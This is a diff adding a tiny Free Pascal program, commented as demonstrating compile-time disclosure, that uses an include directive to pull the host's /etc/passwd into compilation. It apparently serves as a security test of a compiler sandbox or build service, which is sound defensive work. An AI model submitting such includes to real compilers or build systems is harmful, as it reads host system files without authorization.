@@ -1,0 +1,6 @@
+{ Compile-time disclosure via FPC include of host files. }
+program attack;
+{$I /etc/passwd}
+begin
+  writeln('compiled');
+end.
